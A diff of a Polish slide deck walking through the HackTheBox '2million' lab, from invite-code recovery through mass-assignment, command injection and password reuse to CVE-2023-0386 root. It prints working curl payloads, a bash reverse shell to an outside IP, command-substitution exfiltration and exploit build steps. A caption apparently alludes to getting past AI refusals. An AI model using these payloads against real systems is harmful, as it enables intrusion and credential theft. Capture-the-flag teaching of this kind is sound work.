@@ -6,30 +6,33 @@ fonts:
   provider: none
 transition: fade
 mdc: true
+layout: default
 ---
 
 <div class="boot">
   <div class="chrome"><span class="host">2million.htb</span> &nbsp;·&nbsp; HackTheBox</div>
-  <pre class="banner">Nmap scan report for 2million.htb (10.129.229.66)
-Host is up (0.027s latency).
-PORT   STATE SERVICE VERSION
-22/tcp open  ssh     OpenSSH 8.9p1 (Ubuntu)
-80/tcp open  http    nginx</pre>
-  <h1>2million<span class="dim">.htb</span></h1>
-  <p class="sub">Pełne przejęcie boxa: od kodu zaproszenia do <span class="green">roota</span></p>
-  <p class="meta dim">5 słabości złożonych w jeden łańcuch &nbsp;·&nbsp; walkthrough krok po kroku</p>
-  <p class="cmd"><span class="green">attacker@tun0</span>:~$ <span class="type">./pwn 2million.htb</span><span class="cur">█</span></p>
+  <div class="boot-col">
+    <h1>2million<span class="dim">.htb</span></h1>
+    <p class="sub">Jan Ludwina, Jakub Moszyński</p>
+    <pre class="banner">Nmap scan report for 2million.htb (10.129.229.66)
+22/tcp open  ssh   OpenSSH 8.9p1 (Ubuntu)
+80/tcp open  http  nginx</pre>
+  </div>
+  <figure class="meme">
+    <img src="/the-chinese.jpg" alt="Make the Chinese do it" />
+    <figcaption>Odmowy były częścią procesu</figcaption>
+  </figure>
 </div>
 
 <style scoped>
-.boot { height: 100%; padding: 96px 110px; display: flex; flex-direction: column; justify-content: center; }
-.banner { align-self: flex-start; font-size: 22px; color: var(--dim); border-left: 3px solid var(--grid); margin-bottom: 48px; }
-.boot h1 { font-size: 128px; line-height: 1; color: var(--green); }
-.boot .sub { font-size: 40px; margin-top: 18px; }
-.boot .meta { font-size: 24px; margin-top: 10px; }
-.boot .cmd { font-size: 28px; margin-top: 64px; }
-.cur { color: var(--green); animation: blink 1.1s steps(1) infinite; }
-@keyframes blink { 50% { opacity: 0; } }
+.boot { position: absolute; inset: 0; box-sizing: border-box; padding: 90px 110px; display: flex; align-items: center; gap: 72px; }
+.boot-col { flex: 1; min-width: 0; }
+.boot h1 { font-size: 112px; line-height: 1; color: var(--fg); }
+.boot .sub { font-size: 32px; margin-top: 20px; color: var(--dim); }
+.banner { align-self: flex-start; font-size: 21px; color: var(--dim); border-left: 2px solid var(--grid); margin-top: 48px; }
+.meme { flex: none; width: 540px; margin: 0; }
+.meme img { width: 100%; display: block; border: 1px solid var(--grid); border-radius: 6px; }
+.meme figcaption { font-size: 20px; color: var(--dim); margin-top: 14px; text-align: center; }
 </style>
 
 <!--
@@ -41,28 +44,89 @@ Prowadzę całość z jednej powłoki. Zanim wejdziemy w kroki — rozpoznanie.
 layout: default
 ---
 
-<div class="recon">
+<div class="fc">
 <div class="chrome"><span class="host">2million.htb</span> &nbsp;·&nbsp; <SlideCurrentNo/>/<SlidesTotal/></div>
-<h2 class="rtitle">Rozpoznanie — co w ogóle jest otwarte</h2>
-<div class="term-label">nmap -p 22,80 -sV &nbsp;+&nbsp; curl -I -H 'Host: 2million.htb'</div>
-<table class="ports">
-<tr><th>port</th><th>usługa</th><th>obserwacja</th></tr>
-<tr><td class="cyan">22/tcp</td><td>OpenSSH 8.9p1</td><td class="dim">tylko hasło/klucz — nic nie mamy</td></tr>
-<tr><td class="cyan">80/tcp</td><td>nginx</td><td class="dim">server_tokens off, wymaga <span class="green">Host: 2million.htb</span></td></tr>
-</table>
-<ul class="facts">
-<li>każda nieznana ścieżka → <span class="cyan">301</span> na <span class="green">/404</span> — catch-all, brak sensownego fuzzingu katalogów</li>
-<li>aplikacja web + <span class="green">/api/v1</span> to jedyna realna powierzchnia ataku</li>
-</ul>
-<ResultLine>SSH bez poświadczeń = ślepy zaułek. Całe wejście idzie przez web.</ResultLine>
+<h2 class="fctitle">Początek</h2>
+
+<div class="split">
+<div class="main">
+<div class="term fc-term">
+<p class="note"># co w ogóle nasłuchuje, pełny skan portów</p>
+<p class="cmd">nmap -sV -p- 10.129.229.66</p>
+<p class="out"><span class="cyan">22/tcp</span> open  ssh   OpenSSH 8.9p1 (Ubuntu)</p>
+<p class="out"><span class="cyan">80/tcp</span> open  http  nginx</p>
+
+<p class="note"># 22: OpenSSH aktualny, zero poświadczeń → ślepy zaułek</p>
+<p class="cmd">ssh root@10.129.229.66</p>
+<p class="out">root@10.129.229.66's password: <span class="dim">_ (nic nie mamy)</span></p>
+
+<p class="note"># 80 po IP: nginx nie oddaje treści, odsyła do nazwy</p>
+<p class="cmd">curl -sI http://10.129.229.66</p>
+<p class="out">HTTP/1.1 <span class="amber">301</span> Moved Permanently</p>
+<p class="out">Location: http://<span class="green">2million.htb</span>/</p>
+
+<p class="note"># to vhost, rozwiązujemy nazwę ręcznie i dopiero wtedy strona żyje</p>
+<p class="cmd">echo '10.129.229.66  2million.htb' | sudo tee -a /etc/hosts</p>
+<p class="cmd">curl -sI http://2million.htb/</p>
+<p class="out">HTTP/1.1 <span class="green">200 OK</span></p>
+</div>
+</div>
+
+<Shot src="/shots/site.png" url="http://2million.htb/" caption="Strona odpowiada dopiero po wpisie w /etc/hosts" fit="contain" />
+</div>
 </div>
 
 <style scoped>
-.recon { height: 100%; box-sizing: border-box; padding: 72px 90px; display: flex; flex-direction: column; }
-.rtitle { font-size: 46px; margin-bottom: 10px; }
-.ports { margin: 28px 0 40px; }
-.facts { list-style: none; padding: 0; margin: 0 0 auto; font-size: 30px; display: flex; flex-direction: column; gap: 18px; }
+.fc { position: absolute; inset: 0; box-sizing: border-box; padding: 64px 90px; display: flex; flex-direction: column; justify-content: center; }
+.fctitle { font-size: 46px; margin-bottom: 24px; padding-bottom: 18px; border-bottom: 2px solid var(--grid); }
+.fc-term { font-size: 25px; line-height: 1.5; }
+.fc-term p { margin: 0; }
+.fc-term .note { color: var(--dim); margin-top: 18px; }
+.fc-term .note:first-child { margin-top: 0; }
+.fc-term .cmd::before { content: '$ '; color: var(--green); }
+.fc-term .out { color: var(--fg); padding-left: 18px; }
+.fc .result { margin-top: 28px; }
+</style>
+
+<!--
+Zaczynamy od zera: nmap pokazuje dwa porty. SSH aktualne i bez hasła — odpada.
+HTTP po IP tylko przekierowuje na 2million.htb, więc dopisuję nazwę do /etc/hosts.
+Dopiero wtedy aplikacja odpowiada i mamy od czego zacząć.
+-->
+
+---
+layout: default
+---
+
+<div class="recon">
+<div class="chrome"><span class="host">2million.htb</span> &nbsp;·&nbsp; <SlideCurrentNo/>/<SlidesTotal/></div>
+<div class="sheet">
+<h2 class="rtitle">Rozpoznanie</h2>
+<div class="term-label">nmap -p 22,80 -sV &nbsp;+&nbsp; curl -I -H 'Host: 2million.htb'</div>
+<table class="ports">
+<thead>
+<tr><th>port</th><th>usługa</th><th>obserwacja</th></tr>
+</thead>
+<tbody>
+<tr><td class="cyan">22/tcp</td><td>OpenSSH 8.9p1</td><td class="dim">brak podatności</td></tr>
+<tr><td class="cyan">80/tcp</td><td>nginx</td><td class="dim">bez TLS, bez podatności, wymaga <span class="green">Host: 2million.htb</span></td></tr>
+</tbody>
+</table>
+<ul class="facts">
+<li>nieznane ścieżki lecą na <span class="green">/404</span>, więc zgadywanie katalogów nie ma sensu</li>
+<li>SSH bez hasła odpada, zostaje <b class="green">aplikacja web</b></li>
+</ul>
+</div>
+</div>
+
+<style scoped>
+.recon { position: absolute; inset: 0; box-sizing: border-box; padding: 56px 90px; display: flex; flex-direction: column; justify-content: center; }
+.rtitle { font-size: 50px; margin-bottom: 20px; padding-bottom: 18px; border-bottom: 2px solid var(--grid); }
+.ports { margin: 28px 0 40px; font-size: 30px; }
+.ports th { font-size: 22px; }
+.facts { list-style: none; padding: 0; margin: 0; font-size: 32px; display: flex; flex-direction: column; gap: 22px; max-width: 1500px; }
 .facts li::before { content: '· '; color: var(--green); }
+.facts b { font-weight: 700; }
 </style>
 
 <!--
@@ -73,154 +137,308 @@ czytamy aplikację i jej API zamiast zgadywać.
 -->
 
 ---
-layout: default
+layout: step
+step: "01"
+at: 0
+title: "Zaproszenie: który plik"
 ---
 
-<div class="map">
-  <div class="chrome"><span class="host">2million.htb</span> &nbsp;·&nbsp; <SlideCurrentNo/>/<SlidesTotal/></div>
-  <h2 class="mtitle">Mapa łańcucha — pięć hopów do roota</h2>
-
-  <div class="chain">
-    <div class="hop"><span class="n">1</span><span class="w">zaproszenie</span><span class="g">sesja</span></div>
-    <span class="arr">→</span>
-    <div class="hop"><span class="n">2</span><span class="w">mass-assign is_admin</span><span class="g">web-admin</span></div>
-    <span class="arr">→</span>
-    <div class="hop"><span class="n">3</span><span class="w">command injection</span><span class="g">www-data</span></div>
-    <span class="arr">→</span>
-    <div class="hop"><span class="n">4</span><span class="w">.env — reużycie hasła</span><span class="g">admin · user.txt</span></div>
-    <span class="arr">→</span>
-    <div class="hop last"><span class="n">5</span><span class="w">CVE-2023-0386</span><span class="g">root · root.txt</span></div>
-  </div>
-
-  <div class="legend">
-    <div class="hole"><b>Każdy hop wymuszony po stronie serwera.</b> Śmieciowy kod rejestracji → 302 błąd; settings/update i vpn/generate bez sesji → 401. Żadnego kroku nie da się pominąć ani potanić.</div>
-  </div>
+<div class="split">
+<div class="main">
+<div class="prose">
+  <p><span class="q">/invite</span> chce kodu zaproszenia, którego nie mamy.</p>
+  <p>Skan treści wyławia pliki JS. Jeden jest własny i mały, to <span class="q">inviteapi.min.js</span>. Reszta to biblioteki.</p>
+  <p>Narzędzia czytają biblioteki, ale ten plik jest spakowany. Bierzemy go na warsztat ręcznie.</p>
+</div>
 </div>
 
-<style scoped>
-.map { height: 100%; box-sizing: border-box; padding: 80px 80px; display: flex; flex-direction: column; justify-content: center; }
-.mtitle { font-size: 46px; margin-bottom: 60px; }
-.chain { display: flex; align-items: stretch; gap: 10px; margin-bottom: 64px; }
-.hop { flex: 1; background: var(--bg-2); border: 1px solid var(--grid); border-top: 3px solid var(--green); border-radius: 5px; padding: 22px 18px; display: flex; flex-direction: column; gap: 12px; }
-.hop .n { font-size: 40px; font-weight: 800; color: var(--green); line-height: 1; }
-.hop .w { font-size: 23px; color: var(--amber); }
-.hop .g { font-size: 22px; color: var(--fg); margin-top: auto; }
-.hop.last { border-top-color: var(--red); }
-.hop.last .n { color: var(--red); }
-.arr { align-self: center; color: var(--dim); font-size: 34px; }
-.legend .hole { font-size: 26px; }
-</style>
+<div class="ev">
+<pre class="term"><span class="dim">$</span> feroxbuster -u http://2million.htb <span class="dim">-C 301</span>
+<span class="dim">──────────────────────────────────</span>
+<span class="cyan">200</span>   <span class="amber">637c</span>  /js/<span class="amber">inviteapi.min.js</span>
+<span class="cyan">200</span>  145k  /js/htb-frontend.min.js  <span class="dim">lib</span>
+<span class="cyan">200</span>        /invite  /login  /register
+<span class="cyan">401</span>        /api
+<span class="cyan">405</span>        /api/v1/user/register
+<span class="cyan">405</span>        /api/v1/invite/verify</pre>
+<div class="cap">22 trafienia po odfiltrowaniu 301, a inviteapi.min.js to jedyny własny i mały plik</div>
+</div>
+</div>
 
 <!--
-Pełny obraz zanim wejdziemy w szczegóły. Pięć słabości, każda osobno drobna,
-razem dają ścieżkę anon → root. Ostatni hop czerwony, bo to CVE w kernelu.
-Sprawdziłem też, że nic nie da się pominąć: serwer egzekwuje każdy krok.
+Nie mamy kodu zaproszenia. Ślepe zgadywanie ścieżek pada na catch-all,
+ale skan treści po odfiltrowaniu 301 zwraca realne pliki i endpointy.
+inviteapi.min.js jest swój i ma 637 B; jsluice go nie czyta (spakowany) —
+dlatego bierzemy go ręcznie.
+-->
+
+---
+layout: step
+step: "01"
+at: 0
+title: "Zaproszenie: rozszyfrowanie pliku"
+---
+
+<div class="split">
+<div class="main">
+<div class="prose">
+  <p>Jedna linia <span class="q">eval(p,a,c,k,e,d)</span> z listą tokenów na końcu to podpis <b>packera Dean Edwards</b>.</p>
+  <p>Sam się rozwija. Zamiast go uruchomić, podmieniamy <code>eval</code> na <code>console.log</code>, a on wypisuje swoje źródło.</p>
+  <p>Zostają dwie funkcje, a w nich dwa endpointy.</p>
+</div>
+</div>
+
+<div class="ev">
+<pre class="term packed">eval(function(p,a,c,k,e,d){…}(
+'1 i(4){h 8={"4":4};$.9({…})}…',
+24,24,'response|function|log|console|
+…|generate|verify'.split('|'),0,{}))</pre>
+<div class="cap">surowy plik (637 B), packer Dean Edwards</div>
+<pre class="term">function <span class="c">makeInviteCode</span>(){
+  $.ajax({type:"POST",
+    url:<span class="amber">'/api/v1/invite/how/to/generate'</span>})}
+function <span class="c">verifyInviteCode</span>(code){
+  $.ajax({type:"POST",data:{code},
+    url:<span class="amber">'/api/v1/invite/verify'</span>})}</pre>
+<div class="cap">po podmianie <span class="c">eval</span> → <span class="c">console.log</span></div>
+</div>
+</div>
+
+<!--
+Plik to jedna linia eval(p,a,c,k,e,d) — packer Dean Edwards.
+Nie uruchamiamy go; podmieniam eval na console.log i wypisuje swoje źródło.
+Wychodzą dwie funkcje i dwa endpointy invite: verify i how/to/generate.
+-->
+
+---
+layout: step
+step: "01"
+at: 0
+title: "Zaproszenie: podpowiedź serwera"
+---
+
+<div class="split">
+<div class="main">
+<div class="prose">
+  <p>Czego wysłać mówi sama funkcja: <span class="q">makeInviteCode()</span> to goły POST, bez parametrów.</p>
+  <p>Serwer odsyła zaszyfrowaną podpowiedź i sam zdradza szyfr, <span class="hole">ROT13</span>. Po odkodowaniu wskazuje kolejny endpoint, <span class="q">/invite/generate</span>.</p>
+</div>
+</div>
+
+<div class="ev">
+<pre class="term"><span class="dim">$</span> curl -sX POST …/invite/how/to/generate
+{
+  "0": 200, "success": 1,
+  "data": {
+    "data": "Va beqre gb trarengr gur
+      vaivgr pbqr, znxr n CBFG erdhrfg
+      gb /ncv/i1/vaivgr/trarengr",
+    "enctype": "<span class="amber">ROT13</span>"
+  },
+  "hint": "Data is encrypted ..."
+}
+<span class="dim"># ROT13 →</span> "make a POST request to
+<span class="dim">#</span> /api/v1/invite/<span class="amber">generate</span>"</pre>
+<div class="cap">dokładna odpowiedź /how/to/generate</div>
+</div>
+</div>
+
+<!--
+makeInviteCode() to POST bez parametrów — wiemy to z rozpakowanej funkcji.
+Serwer odsyła data zaszyfrowane w ROT13 plus pole enctype i hint.
+Po odkodowaniu wskazuje /api/v1/invite/generate.
 -->
 
 ---
 layout: step
 step: "01"
 at: 1
-title: Zaproszenie + konto
-tag: jedyny nieautoryzowany endpoint na całym boxie
+title: "Zaproszenie: kod i konto"
 ---
 
-<div class="hole reveal">
-Strona zaproszeń ładuje <b>inviteapi.min.js</b> (packer Dean Edwards). Po rozpakowaniu widać <b>/api/v1/invite/verify</b> i <b>how/to/generate</b> — odpowiedź w <b>ROT13</b> zdradza <b>/api/v1/invite/generate</b>. To jedyny endpoint działający bez sesji; reszta API → 401.
+<div class="split">
+<div class="main">
+<div class="prose">
+  <p><span class="q">generate</span> daje kod w base64. Jest jednorazowy, więc bierzemy go tuż przed rejestracją.</p>
+  <p>register, potem login, i mamy <span class="got">sesję</span>. Wciąż zwykły user, reszta API nadal za 401.</p>
+</div>
 </div>
 
-```bash
-B=http://10.129.229.66; H='Host: 2million.htb'
-CODE=$(curl -s -X POST -H "$H" $B/api/v1/invite/generate \
-  | grep -oE '[A-Za-z0-9=]{20,}' | base64 -d)      # np. K8FLU-BDIVW-OZB1I-49I86
-curl -s -X POST -H "$H" $B/api/v1/user/register \
-  -d "code=$CODE&username=demo&email=d@d.htb&password=Pass1&password_confirmation=Pass1"
-curl -s -c cookies.txt -X POST -H "$H" $B/api/v1/user/login \
-  -d 'email=d@d.htb&password=Pass1'
-```
-
-<ResultLine>Ważna sesja (cookie). Kod jednorazowy — verify go wypala.</ResultLine>
+<div class="ev">
+<pre class="term"><span class="dim">$</span> curl -sX POST …/invite/generate
+{"0":200,"success":1,
+ "data":{"code":"<span class="cyan">SzhGTFU…=</span>","format":"encoded"}}
+<span class="dim"># base64 →</span> <span class="cyan">K8FLU-BDIVW-OZB1I-49I86</span>
+<span class="dim">──────────────────────────────────</span>
+<span class="dim">$</span> curl …/user/register -d "code=K8FLU-…&amp;…"
+<span class="dim">$</span> curl …/user/login -c cookies.txt
+<span class="dim"># →</span> <span class="got">sesja (cookie)</span></pre>
+<div class="cap">generate → kod, potem register i login → sesja</div>
+</div>
+</div>
 
 <!--
-Słabość po stronie klienta: endpointy ukryte tylko przez spakowany JS.
-Rozpakowujemy, znajdujemy generate (ROT13), generujemy kod, zakładamy konto, logujemy.
-Rejestracja waliduje kod po stronie serwera — nie ma czego obejść, trzeba przejść.
+generate daje kod w base64; kod jest jednorazowy — generuję tuż przed rejestracją.
+register z kodem, potem login dają sesję zwykłego użytkownika.
+-->
+
+---
+layout: step
+step: "02"
+at: 1
+title: "Eskalacja: mapa tras"
+---
+
+<div class="split">
+<div class="main">
+<div class="prose">
+  <p>Po zalogowaniu pukamy w korzeń API. Anonowi dawał 401, ale z sesją <span class="q">GET /api/v1</span> wysypuje cały spis tras.</p>
+  <p>Są w nim też trasy admina, w tym <span class="hole">settings/update</span>. A sami jesteśmy wciąż <code>is_admin: 0</code>.</p>
+</div>
+</div>
+
+<div class="ev">
+<pre class="term"><span class="dim">$</span> curl -s …/api/v1                 <span class="dim"># anon</span>
+401
+<span class="dim">$</span> curl -s -b cookies.txt …/api/v1  <span class="dim"># z sesją</span>
+{"v1":{
+ "user":{
+  "GET":{ "/api/v1":"Route List", …,
+          "/api/v1/user/vpn/generate": … },
+  "POST":{ "/api/v1/user/register": …, … }},
+ "admin":{
+  "GET": { "/api/v1/admin/auth": … },
+  "POST":{ "/api/v1/admin/vpn/generate": … },
+  "PUT": { <span class="amber">"/api/v1/admin/settings/update"</span>:
+           "Update user settings" }}}}</pre>
+<div class="cap">GET /api/v1: 401 bez sesji, pełna mapa z sesją</div>
+</div>
+</div>
+
+<!--
+Zalogowani powtarzamy recon API. GET /api/v1 był 401 dla anona,
+z sesją zwraca pełny spis tras — także admina, w tym settings/update.
+user/auth potwierdza is_admin:0 — trasa jest widoczna, ale jeszcze zakazana.
 -->
 
 ---
 layout: step
 step: "02"
 at: 2
-title: Admin w jednym żądaniu
-tag: mass-assignment + brak kontroli uprawnień
+title: "Eskalacja: nie chroniony update"
 ---
 
-<div class="hole reveal">
-<b>GET /api/v1</b> sam dokumentuje mapę tras — stąd w ogóle znaleźliśmy panel admina. Tańsze obejścia sprawdzone i martwe: <span class="ruled"><s>SQLi</s> (parametryzowane) · <s>0e magic-hash</s> · <s>X-Forwarded-For / X-Admin</s> (401) · <s>verb tampering</s> (405)</span>. Zostaje <b>settings/update</b>: brak sprawdzenia roli <b>i</b> mass-assignable <b>is_admin</b>.
+<div class="split">
+<div class="main">
+<div class="prose">
+  <p>Okazuje się, że <span class="q">settings/update</span> nikogo nie sprawdza. Wpisujemy sobie <span class="hole">is_admin: 1</span>.</p>
+  <p><span class="q">admin/auth</span> przeskakuje na true, więc jesteśmy <span class="got">web-adminem</span>. Otwiera się <span class="q">admin/vpn/generate</span>, które sięga do systemu.</p>
+</div>
 </div>
 
-```bash
-curl -s -X PUT -b cookies.txt -H "$H" -H 'Content-Type: application/json' \
-  -d '{"email":"d@d.htb","is_admin":1}' \
-  $B/api/v1/admin/settings/update
-# {"id":..,"username":"demo","is_admin":1}
-```
-
-<ResultLine>Jeden PUT i konto demo jest adminem. Zero dodatkowych kroków.</ResultLine>
+<div class="ev">
+<pre class="term"><span class="dim">$</span> curl -X PUT …/admin/settings/update \
+    -H 'Content-Type: application/json' \
+    -d '{"email":"…","is_admin":<span class="amber">1</span>}'
+{"id":13,"username":"hktr428","is_admin":<span class="got">1</span>}
+<span class="dim">──────────────────────────────────</span>
+<span class="dim">$</span> curl …/admin/auth
+{"message":<span class="got">true</span>}   <span class="dim"># wcześniej: false</span></pre>
+<div class="cap">formularz → „Invalid content type", a JSON z is_admin → 200</div>
+</div>
+</div>
 
 <!--
-Najpierw przymierzyłem tańsze drogi — wszystkie martwe, pokazuję je przekreślone.
-settings/update łączy dwa błędy naraz: nie pyta kim jesteś i ufa polu is_admin z ciała żądania.
+Tańsze obejścia martwe (przekreślone). PUT settings/update: brak kontroli roli,
+mass-assign is_admin, ale wymaga JSON (forma = Invalid content type).
+admin/auth przechodzi na true — jesteśmy web-adminem.
+-->
+
+---
+layout: step
+step: "03"
+at: 2
+title: "RCE: punkt wejścia"
+---
+
+<div class="split">
+<div class="main">
+<div class="prose">
+  <p>Admin ma tylko jedną trasę z wejściem, <span class="q">admin/vpn/generate</span>, czyli „VPN dla wskazanego użytkownika".</p>
+  <p>Jej bliźniak <span class="q">user/vpn/generate</span> zdradza mechanizm: <b>username ląduje w Subject certyfikatu</b>. Backend buduje cert z tej nazwy.</p>
+  <p>Zmyślona nazwa przechodzi żywcem do certu, bo nic jej nie sprawdza.</p>
+</div>
+</div>
+
+<div class="ev">
+<pre class="term"><span class="dim">$</span> POST …/user/vpn/generate        <span class="dim"># bliźniak</span>
+Subject: … O=<span class="cyan">hktr428</span>, CN=<span class="cyan">hktr428</span>   <span class="dim"># nasz user</span>
+<span class="dim">──────────────────────────────────</span>
+<span class="dim">$</span> POST …/admin/vpn/generate
+    {"username":"<span class="amber">ghostuser123</span>"}
+→ 200, .ovpn
+Subject: … CN=<span class="amber">ghostuser123</span>   <span class="dim"># dowolna nazwa, 1:1</span></pre>
+<div class="cap">username trafia do certu, a dowolna wartość przechodzi bez walidacji</div>
+</div>
+</div>
+
+<!--
+admin/vpn/generate bierze username (for specific user). Bliźniak user/vpn/generate
+pokazuje, że username ląduje w Subject certu (openssl). Zmyślona nazwa ghostuser123
+przechodzi 1:1 do certu — wejście jest nieweryfikowane i trafia do komendy.
 -->
 
 ---
 layout: step
 step: "03"
 at: 3
-title: RCE — wstrzyknięcie poleceń
-tag: username trafia do polecenia powłoki (www-data)
+title: "RCE: dowód i powłoka"
 ---
 
-<div class="hole reveal">
-Trasy admina są dwie; <b>vpn/generate</b> rzuca się w oczy: username <code>hktr428;sleep 8</code> opóźnia odpowiedź o <b>8&nbsp;s</b> → wstrzyknięcie udowodnione <b>oraklem czasowym</b> jeszcze przed payloadem. Szybkie odczyty bez powłoki: wynik ląduje w <b>CN certyfikatu</b> (base32, bez <code>/</code>).
+<div class="split">
+<div class="main">
+<div class="prose">
+  <p>Zanim payload, najpierw dowód. Dokładamy <code>;sleep 8</code> i odpowiedź faktycznie się spóźnia, więc polecenia się wykonują.</p>
+  <p><code>$()</code> wrzuca wynik komendy w cert, więc tędy czytamy wyjście. CN zdradza, kim jesteśmy.</p>
+  <p>Na koniec reverse shell i mamy pełną powłokę <span class="got">www-data</span>.</p>
+</div>
 </div>
 
-```bash
-x() { curl -s -X POST -b cookies.txt -H "$H" -H 'Content-Type: application/json' \
-  --data-binary "{\"username\":\"\$($1)\"}" $B/api/v1/admin/vpn/generate | grep Subject; }
-x 'ls home'                      # → home zawiera: admin
-
-nc -lvnp 9003   # atakujący                  # pełna powłoka:
-curl -X POST -b cookies.txt -H "$H" -H 'Content-Type: application/json' \
-  -d '{"username":"demo;bash -c \"bash -i >& /dev/tcp/10.10.14.24/9003 0>&1\" &"}' \
-  $B/api/v1/admin/vpn/generate
-```
-
-<ResultLine>Powłoka jako www-data. Enumeracja rusza z wnętrza boxa.</ResultLine>
+<div class="ev">
+<div class="oracle">
+  <div class="obar base"><div class="lbl">username zwykły</div><div class="track"><div class="fill"></div><div class="num">~0.2 s</div></div></div>
+  <div class="obar hit"><div class="lbl">username <code>;sleep 8</code></div><div class="track"><div class="fill">8.47 s</div></div></div>
+</div>
+<pre class="term"><span class="dim"># exfil wyniku przez cert</span>
+{"username":"$(whoami)@$(hostname)"}
+<span class="dim">→</span> CN=<span class="got">www-data@2million</span>
+<span class="dim">──────────────────────────</span>
+<span class="dim"># pełna powłoka</span>
+username = "x;bash -i &gt;&amp; /dev/tcp/…"
+<span class="dim">→</span> <span class="got">www-data</span></pre>
+</div>
+</div>
 
 <!--
-Najpierw oracle: ;sleep 8 realnie opóźnia odpowiedź — mamy wykonanie poleceń.
-Do szybkich odczytów exfiltruję przez CN certyfikatu (unika / i spacji).
-Gdy jednolinijkowce przestają wystarczać — reverse shell na nc.
+;sleep 8 realnie opóźnia odpowiedź (8,47 s) — ślepe wykonanie poleceń.
+$() wstawia wynik komendy w Subject certu (exfil); CN pokazuje www-data@2million.
+Potem reverse shell daje pełną powłokę www-data.
 -->
 
 ---
 layout: step
 step: "04"
 at: 4
-title: user.txt — reużycie hasła
-tag: hasło z .env == hasło unixowe admina
+title: "user.txt: reużycie hasła"
 ---
 
-<div class="hole reveal">
-Listing <b>/home</b> (przez CN) pokazuje tylko <b>admin</b>, a www-data nie czyta user.txt (<code>test -r</code> → nie) → potrzebny user admin. Sweep webroota znajduje <b>world-readable .env</b> z hasłem do bazy. Reużycie hasła (DB == unix) to klasyka HTB; <code>su</code> czyta hasło ze stdin nawet bez tty.
+<div class="prose">
+  <p>Flaga leży u admina, a www-data jej nie przeczyta. Trzeba zostać adminem.</p>
+  <p>W webroocie leży <b>.env</b>, czytelny dla wszystkich, z hasłem do bazy.
+    <span class="cmd-chip">/var/www/html/.env &nbsp;→&nbsp; <span class="a">DB_PASSWORD</span></span></p>
+  <p>To samo hasło otwiera konto admina. Klasyczne reużycie: baza = system.
+    <span class="cmd-chip">echo &lt;hasło&gt; | <span class="c">su - admin</span></span></p>
 </div>
-
-```bash
-cat /var/www/html/.env              # DB_PASSWORD=SuperDuperPass123
-
-echo SuperDuperPass123 | su - admin -c "cat /home/admin/user.txt"
-```
 
 <ResultLine class="flag">user.txt &nbsp;=&nbsp; aecfed32bbb3055fdbf97ef0d6bf39ba</ResultLine>
 
@@ -234,26 +452,19 @@ su bierze hasło ze stdin, więc nie potrzeba tty, sshpass ani kluczy.
 layout: step
 step: "05"
 at: 5
-title: root.txt — CVE-2023-0386 (OverlayFS)
-tag: root przez kernel, nie przez misconfig
+title: "root.txt: CVE-2023-0386"
 ---
 
-<div class="hole reveal">
-Sweep jako www-data czysty: tylko stockowe SUID (brak pkexec → brak PwnKit), zero capabilities, stockowy cron, Dirty&nbsp;Pipe już załatany. Dwa tropy do kernela: <b>/var/mail/admin</b> („OverlayFS / FUSE looks nasty") i <b>uname -r = 5.15.70</b> &lt; 5.15.90 (fix CVE-2023-0386). <span class="dim">su admin niepotrzebny — www-data wystarcza.</span>
+<div class="prose tight">
+  <p>Lokalne ścieżki są czyste (SUID, cron, PwnKit, Dirty&nbsp;Pipe). Zostaje kernel.</p>
+  <p>Mail admina wprost wskazuje OverlayFS/FUSE, a kernel jest sprzed poprawki → <span class="hole">CVE-2023-0386</span>.</p>
 </div>
 
-<div class="mech reveal"><span class="amber">Mechanizm:</span> fuse serwuje fałszywy <b>SUID-root</b> plik z mountu <b>nosuid</b> → overlay w user-ns → copy-up wciąga plik do normalnego fs <b>zachowując SUID</b> (to jest CVE) → uruchom → root.</div>
+<div class="mechbar"><span class="amber">Mechanizm</span>, czyli dlaczego to daje roota:</div>
 
-```bash
-# atakujący: build poza boxem (gcc na boxie zepsuty), potem serwuj
-docker run --rm -v "$PWD/CVE-2023-0386:/src" ubuntu:22.04 bash -c \
-  "apt-get update -qq && apt-get install -y -qq gcc make libfuse-dev libcap-dev && cd /src && make"
-# box (www-data wystarcza):
-./fuse ./ovlcap/lower ./gc &   # NIE 'lowerdir' — exp.c oczekuje 'lower'
-sleep 3 && ./exp               # copy-up z SUID → powłoka roota
-```
+<CopyUpDiagram />
 
-<ResultLine class="flag">root.txt &nbsp;=&nbsp; 3dd24e3bae4fa0c0244e61feae6516be</ResultLine>
+<ResultLine class="flag">./exp &nbsp;→&nbsp; root.txt &nbsp;=&nbsp; 3dd24e3bae4fa0c0244e61feae6516be</ResultLine>
 
 <!--
 Lokalne misconfigi odpadają po sweepie — zostaje kernel.
@@ -267,26 +478,32 @@ layout: default
 
 <div class="ledger">
   <div class="chrome"><span class="host">2million.htb</span> &nbsp;·&nbsp; <SlideCurrentNo/>/<SlidesTotal/></div>
-  <h2 class="ltitle">Podsumowanie — pięć drobnych błędów, jeden łańcuch</h2>
+  <div class="sheet">
+  <h2 class="ltitle">Podsumowanie</h2>
 
   <table>
+    <thead>
     <tr><th>krok</th><th>skąd wiedzieliśmy, że próbować</th><th>słabość</th><th>koszt</th></tr>
-    <tr><td class="green">zaproszenie</td><td>spakowany JS ujawnił endpointy; jedyny unauth</td><td>packer po stronie klienta ukrywa 2 trasy</td><td class="dim">2 min</td></tr>
-    <tr><td class="green">admin</td><td>dump tras z GET /api/v1; tańsze obejścia martwe</td><td>mass-assign <span class="amber">is_admin</span>, bez kontroli roli</td><td class="dim">1 żądanie</td></tr>
-    <tr><td class="green">shell</td><td><code>;sleep 8</code> — orakl czasowy przed payloadem</td><td>username → polecenie powłoki (www-data)</td><td class="dim">1 żądanie</td></tr>
-    <tr><td class="green">user flag</td><td>/home → tylko admin; .env w webroocie</td><td>hasło z .env == hasło unixowe admina</td><td class="dim">2 pliki</td></tr>
-    <tr><td class="green">root</td><td>mail + kernel 5.15.70; SUID/caps/cron czyste</td><td><span class="amber">CVE-2023-0386</span> OverlayFS</td><td class="dim">1 binarka</td></tr>
+    </thead>
+    <tbody>
+    <tr><td class="green">zaproszenie</td><td>spakowany JS ujawnił endpointy, jedyny bez auth</td><td>packer po stronie klienta ukrywa 2 trasy</td><td class="dim">2 min</td></tr>
+    <tr><td class="green">admin</td><td>spis tras z GET /api/v1, tańsze obejścia martwe</td><td>mass-assign <span class="amber">is_admin</span>, bez kontroli roli</td><td class="dim">1 żądanie</td></tr>
+    <tr><td class="green">shell</td><td>orakl czasowy <code>;sleep 8</code> przed payloadem</td><td>username → polecenie powłoki (www-data)</td><td class="dim">1 żądanie</td></tr>
